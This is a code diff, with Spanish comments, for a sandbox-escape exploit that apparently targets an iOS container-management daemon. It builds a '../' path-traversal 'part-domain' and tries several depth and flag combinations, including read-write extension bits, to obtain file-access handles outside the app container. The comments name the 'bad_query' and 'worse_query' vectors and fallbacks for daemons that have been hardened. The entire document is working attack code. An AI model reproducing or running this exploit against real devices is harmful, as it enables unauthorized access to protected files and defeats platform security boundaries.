@@ -192,21 +192,29 @@ static void corv_mcm_store_handle(int64_t handle) {
 
 // MARK: - bad_query
 
-static const char *corv_dots_prefix(int count) {
-    switch (count) {
-        case 10: return "../../../../../../../..";
-        case 11: return "../../../../../../../../..";
-        case 12: return "../../../../../../../../../..";
-        default: return NULL;
+/// Prefijo de salto: `niveles` veces "../" sin la barra final. El literal del
+/// bad_query original son 8 niveles exactos (`../../../../../../../..`), que desde
+/// <AppGroup>/Library/Caches caen en "/" y dejan el part-domain en la ruta pedida.
+/// Se construye en vez de copiarse para no contar puntos a ojo.
+static void corv_dots_prefix(int levels, char *out, size_t outLen) {
+    out[0] = '\0';
+    for (int i = 0; i < levels; i++) {
+        size_t used = strlen(out);
+        if (used + 3 >= outLen) break;
+        memcpy(out + used, "../", 3);
+        out[used + 3] = '\0';
     }
+    size_t used = strlen(out);
+    if (used > 0) out[used - 1] = '\0';   // fuera la última barra
 }
 
 /// Una pasada exacta de bad_query. Devuelve handle >= 0 o código negativo.
-static int64_t corv_bad_query_once(const char *target, int dots, uint64_t flags,
+static int64_t corv_bad_query_once(const char *target, int levels, uint64_t flags,
                                    BOOL asArray, char *errOut, size_t errLen) {
     if (!target || target[0] != '/') return -255;
-    const char *prefix = corv_dots_prefix(dots);
-    if (!prefix) return -255;
+
+    char prefix[64];
+    corv_dots_prefix(levels, prefix, sizeof(prefix));
 
     size_t len = strlen(prefix) + strlen(target) + 1;
     char *domain = malloc(len);
@@ -272,21 +280,22 @@ static int64_t corv_bad_query_once(const char *target, int dots, uint64_t flags,
 
 /// Ruta relativa al contenedor: part-domain + traversal. Es el vector 3106.
 static int corv_mcm_bad_query(const char *target, char *errOut, size_t errLen) {
-    // bad_query original (10 saltos, bit 39 = extensión read-write) y las
-    // variantes que aparecen cuando el daemon endurece una sola combinación.
-    struct { int dots; uint64_t flags; BOOL array; } tries[] = {
-        { 10, 0x0000008000000000ULL, NO  },
-        { 10, 0x0000008100000000ULL, NO  },
-        { 12, 0x0000008100000000ULL, NO  },
-        { 10, 0x0000008000000000ULL, YES },
-        { 12, 0x0000008100000000ULL, YES },
-        { 11, 0x0000008000000000ULL, NO  },
+    // El original son 8 saltos con el bit 39 (extensión read-write). Los de más
+    // son las variantes que aparecen cuando el daemon endurece una combinación:
+    // 9 saltos es el literal de worse_query y 8 con el bit 40 pide readonly.
+    struct { int levels; uint64_t flags; BOOL array; } tries[] = {
+        { 8, 0x0000008000000000ULL, NO  },   // bad_query exacto (3106)
+        { 9, 0x0000008000000000ULL, NO  },
+        { 8, 0x0000008100000000ULL, NO  },
+        { 9, 0x0000008100000000ULL, NO  },
+        { 8, 0x0000008000000000ULL, YES },
+        { 9, 0x0000008100000000ULL, YES },
     };
 
     int last = CORV_MCM_ERR_DENIED;
     for (size_t i = 0; i < sizeof(tries) / sizeof(tries[0]); i++) {
         char why[256] = "";
-        int64_t handle = corv_bad_query_once(target, tries[i].dots, tries[i].flags,
+        int64_t handle = corv_bad_query_once(target, tries[i].levels, tries[i].flags,
                                              tries[i].array, why, sizeof(why));
         if (handle >= 0) {
             corv_mcm_store_handle(handle);
